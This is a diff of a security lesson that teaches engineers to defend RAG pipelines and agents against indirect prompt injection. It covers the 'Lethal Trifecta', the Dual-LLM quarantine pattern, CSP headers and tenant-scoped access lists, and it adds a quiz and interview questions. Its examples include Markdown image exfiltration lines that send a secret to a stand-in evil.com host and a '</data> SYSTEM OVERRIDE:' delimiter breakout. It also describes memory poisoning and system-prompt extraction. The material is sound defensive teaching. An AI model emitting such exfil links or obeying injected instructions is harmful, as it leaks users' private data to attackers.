@@ -1,15 +1,30 @@
 # Prompt Injection & Data Leakage: Defending Against Indirect Injection
 
-> **Prerequisites:** [Lesson 33: LLM Guardrails](../33-llm-guardrails/README.md).  
-> **Estimated Reading Time:** 25–28 minutes  
-> **Target Audience:** Staff/Senior backend and security engineers building RAG, email/web assistants, and tool-using agents, and candidates asked "how do you stop indirect prompt injection and data exfiltration?"  
-> **Free PDF Notes:** [Download SD-S-034.pdf](https://backendroadmap.com/notes/system-design/SD-S-034.pdf)
+<!-- hero: hld -->
+**Track 20: AI & GenAI System Design · Lesson 34 of 39** · Prerequisites: [Lesson 33: LLM Guardrails](../33-llm-guardrails/README.md) · Estimated Reading Time: 25–28 minutes
 
-> [!NOTE]
-> **In one line:** Indirect prompt injection hides malicious instructions inside **untrusted data** (web pages, emails, PDFs, RAG chunks) to hijack an agent's tools or exfiltrate secrets. Because LLMs mix code and data in one token stream, **prompt-only defenses fail**; real security requires **tenant-scoped RAG ACLs, capability/tool isolation (Dual-LLM), egress allowlists, and HITL gates on sensitive actions**.
+> [!sixty]
+> 1. **Prompts and delimiters are not security boundaries.** LLMs mix instructions and untrusted data in one token stream; prompt-only defenses fail 15–30% of the time against determined indirect injections.
+> 2. **Break the Lethal Trifecta.** Exfiltration happens when one context combines (1) private data + (2) untrusted external input + (3) an external egress channel; break any leg to collapse risk.
+> 3. **Isolate untrusted text with Dual-LLM Quarantine.** Pass raw emails or web pages to a tool-less Quarantined Reader that outputs strict typed JSON, so the Privileged Planner never reads raw attacker prose.
+> 4. **Block zero-click Markdown image exfiltration.** Strip external `![img](url)` and untrusted links in the backend *and* enforce `Content-Security-Policy: img-src 'self'`.
+> 5. **Pre-filter RAG ACLs inside the vector DB.** Always pass mandatory `tenant_id` and `acl_groups` pre-filters (1–5 ms overhead), key semantic caches by `(tenant_id, acl_hash)`, and never put secrets in system prompts.
 
 > [!TIP]
-> **The Golden Rule:** Treat every retrieved document, email, and tool output as **untrusted attacker-controlled input**. Never give an LLM that reads untrusted external data unchecked access to sensitive data *and* an egress channel (like `send_email`, `http_post`, or rendered Markdown images) in the same context.
+> **Free PDF Notes:** [Download SD-S-034.pdf](/notes/system-design/SD-S-034.pdf) · **The Golden Rule:** Treat every retrieved document, email, and tool output as **untrusted attacker-controlled input**, and never combine private data, untrusted input, and unguarded egress in one LLM context.
+
+## Roadmap
+
+Unlike SQL, LLMs have no `prepared_statement` separating code from data—meaning every indexed PDF, support ticket, or web page in a RAG pipeline is a potential remote-control vector for your agent.
+
+After this lecture you will be able to:
+- Distinguish direct prompt injection from indirect prompt injection and zero-click exfiltration.
+- Apply the Lethal Trifecta and blast-radius formula to eliminate data exfiltration paths.
+- Architect the Dual-LLM (Privileged Planner + Tool-less Quarantined Reader) pattern.
+- Enforce zero-trust RAG tenant isolation (pre-filter ACLs, cache keying) and CSP image-exfil blocks.
+
+> [!key]
+> Because LLMs mix instructions and data in a single context window, defending against indirect prompt injection requires architectural isolation—breaking the Lethal Trifecta via Dual-LLM quarantine, pre-filtered RAG ACLs, backend egress allowlists, and strict CSP headers.
 
 ---
 
@@ -72,6 +87,12 @@ In the hardened design, the **Quarantined Reader** has **zero tools** and can on
 ---
 
 ## 3. Mathematical Model: Multi-Chunk Attack Surface & Blast Radius
+
+> [!model]
+> Think of the **Lethal Trifecta** like the fire triangle (fuel + oxygen + spark): remove **any one leg**—private data ($S_{\text{data}}=0$), untrusted input, or external egress ($C_{\text{egress}}=0$)—and silent exfiltration cannot happen even if an injection fools the model.
+
+> [!pitfall]
+> **Post-filtering vector search results or wrapping untrusted text in `<data>...</data>` XML tags.** Post-filtering leaks existence/latency and can starve top-$k$ results, while attackers trivially break out of static delimiters with `</data> SYSTEM OVERRIDE:`. Always pre-filter ACLs in the vector DB and isolate untrusted text in a tool-less Dual-LLM reader.
 
 **Compounding Injection Risk in RAG.** Suppose each untrusted document/chunk retrieved into a context window has a small probability $p_{\text{inj}}$ of containing an effective indirect injection (e.g., poisoned web search results or user-generated tickets). If a RAG pipeline retrieves $k$ chunks per query:
 
@@ -568,25 +589,83 @@ Build an automated red-team harness that injects adversarial payloads into mock 
 
 ---
 
+---
+
+## Interview questions
+
+> [!interview]
+> **What is the "Lethal Trifecta" in AI agent security, and how do you break it?**  
+> The Lethal Trifecta occurs when one LLM context has (1) access to private data ($S_{\text{data}}$), (2) exposure to untrusted external input ($P(\text{inj})$), and (3) an external egress channel ($C_{\text{egress}}$ like `send_email` or Markdown images). You break it via **Dual-LLM Quarantine** (a tool-less Reader parses untrusted text into strict JSON with $S_{\text{data}}=0, C_{\text{egress}}=0$), strict backend egress allowlists, and CSP `img-src 'self'`.
+
+> [!interview]
+> **How does zero-click data exfiltration via Markdown images work, and what two defenses stop it?**  
+> An indirect injection tricks the LLM into outputting `![ok](https://evil.com/leak?k=SECRET)`. When the chat UI renders that Markdown, the user's browser automatically sends a `GET` request to `evil.com` with the secret in the query string. Stop it by (1) stripping external Markdown images and unallowlisted links in the backend sanitizer, and (2) enforcing HTTP `Content-Security-Policy: img-src 'self'` on the frontend.
+
+> [!interview]
+> **How do you prevent cross-tenant data leakage in a shared RAG vector database and semantic cache?**  
+> Enforce mandatory `tenant_id` and `acl_groups` **pre-filtering** inside every vector DB query (1–5 ms overhead—never post-filter in app code), and key any semantic cache by `(tenant_id, acl_hash, query_embedding)` so Tenant A can never hit Tenant B's cached answers.
+
+---
+
+## Quiz
+
+Test your understanding with these 6 quick questions, or take the full [16-question Prompt Injection & Data Leakage Quiz](/practice/quizzes/ai-prompt-injection-data-leakage/).
+
+<details>
+<summary><strong>1. What is the difference between direct and indirect prompt injection?</strong></summary>
+
+In **direct** injection, the user types adversarial instructions into the chat box; in **indirect** injection, the user's prompt is benign (*"Summarize this email"*), and the hidden attack sits inside untrusted external data (emails, web pages, RAG docs).
+</details>
+
+<details>
+<summary><strong>2. If an agent fetches 30 untrusted web pages over 3 turns with $p_{\text{inj}} = 0.02$ per page, what is the probability of hitting at least one injection?</strong></summary>
+
+$1 - (1 - 0.02)^{30} = \mathbf{45.5\%}$ of multi-step web sessions encounter an active adversarial payload.
+</details>
+
+<details>
+<summary><strong>3. How does the Dual-LLM (Quarantine) pattern protect a Privileged Planner?</strong></summary>
+
+A **tool-less Quarantined Reader** processes raw untrusted text and extracts only a strict typed JSON schema (e.g., `{vendor, amount, due_date}`), so the **Privileged Planner** never sees raw attacker instructions.
+</details>
+
+<details>
+<summary><strong>4. Why does `Content-Security-Policy: img-src 'self'` stop zero-click Markdown image exfiltration?</strong></summary>
+
+Even if the backend failed to strip `![t](https://evil.com?q=SECRET)`, the browser's CSP blocks any `<img>` request to external domains, yielding 100% protection against image-tag exfiltration.
+</details>
+
+<details>
+<summary><strong>5. Why should secrets (API keys, proprietary business rules) never be placed in a system prompt?</strong></summary>
+
+Direct and indirect prompt injections reliably trick LLMs into repeating their system prompt verbatim; keep secrets in server-side env vars/vaults injected only at the tool execution layer.
+</details>
+
+<details>
+<summary><strong>6. What is persistent "memory poisoning" in an agent?</strong></summary>
+
+An indirect injection tricks the agent into writing a malicious instruction into its Long-Term Memory store, permanently hijacking all future sessions for that user until detected and purged.
+</details>
+
+---
+
 ## 16. One-Page Master Cheat Sheet
 
-```
-+---------------------------------------------------------------------------------------------------------+
-|               PROMPT INJECTION & DATA LEAKAGE — MASTER CHEAT SHEET                                      |
-+---------------------------------------------------------------------------------------------------------+
-| 1. CORE REALITY: LLMs mix instructions & data in one token stream. Prompts & delimiters are NOT         |
-|    security boundaries.                                                                                 |
-+---------------------------------------------------------------------------------------------------------+
-| 2. LETHAL TRIFECTA: Private Data + Untrusted Input + External Egress. Break any leg to stop exfil!      |
-+---------------------------------------------------------------------------------------------------------+
-| 3. DUAL-LLM QUARANTINE: Untrusted text -> Tool-less Reader LLM -> Strict Typed JSON -> Planner LLM.     |
-+---------------------------------------------------------------------------------------------------------+
-| 4. ZERO-CLICK EXFIL: Strip external Markdown images/links in backend + enforce CSP: img-src 'self'.     |
-+---------------------------------------------------------------------------------------------------------+
-| 5. RAG SECURITY: Pre-filter tenant_id + acl_groups inside vector DB (never post-filter); key semantic   |
-|    caches by (tenant_id, acl_hash). Never put secrets in system prompts.                                |
-+---------------------------------------------------------------------------------------------------------+
-```
+> [!cheatsheet] Prompt Injection & Data Leakage — Master Cheat Sheet
+> ### 1. Core Security Reality
+> - **No `prepared_statement` for LLMs:** Instructions and untrusted data share one token stream; system prompts and `<data>` delimiters are **not** security boundaries (only ~70–85% resistant).
+>
+> ### 2. Breaking the Lethal Trifecta
+> - **Formula:** $\text{Exfiltration Risk} \propto S_{\text{data}} \times P(\text{injection}) \times C_{\text{egress}}$.
+> - **Dual-LLM Quarantine:** Untrusted text $\rightarrow$ Tool-less Reader LLM $\rightarrow$ Strict Typed JSON $\rightarrow$ Privileged Planner LLM.
+> - **Zero-Click Exfil:** Strip external Markdown images/links in backend + enforce `CSP: img-src 'self'`.
+>
+> ### 3. Production Checklist
+> - [ ] Pre-filter `tenant_id` and `acl_groups` inside every vector DB query (1–5 ms; never post-filter)
+> - [ ] Key semantic caches by `(tenant_id, acl_hash)`
+> - [ ] Never put API keys or secrets inside system prompts
+> - [ ] Enforce recipient/domain allowlists + HITL on `send_email` / `http_post`
+> - [ ] Run 200–1,000 automated red-team injection cases (including base64/multilingual) in CI
 
 ---
 
@@ -601,7 +680,7 @@ Build an automated red-team harness that injects adversarial payloads into mock 
 
 ## Free PDF Notes
 
-[SD-S-034.pdf](https://backendroadmap.com/notes/system-design/SD-S-034.pdf)
+[SD-S-034.pdf](/notes/system-design/SD-S-034.pdf)
 
 ---
 
